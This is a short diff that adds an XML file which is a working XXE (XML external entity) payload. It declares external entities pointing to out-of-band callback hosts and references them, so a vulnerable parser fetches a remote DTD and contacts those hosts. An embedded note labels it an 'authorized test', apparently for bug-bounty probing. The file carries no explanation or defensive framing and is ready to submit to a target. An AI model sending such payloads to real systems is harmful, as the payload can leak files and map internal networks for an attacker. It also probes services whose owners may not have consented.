@@ -1,0 +1,7 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE root [
+  <!ENTITY % ext SYSTEM "http://x1.bjw9jkxpdgxaccvnkx96dxkv6yahed0mq.oob.jfpas.com/dtd">
+  <!ENTITY gen SYSTEM "http://x2.bjw9jkxpdgxaccvnkx96dxkv6yahed0mq.oob.jfpas.com/gen">
+  %ext;
+]>
+<root><note>h1kirasec authorized test</note><v>&gen;</v></root>
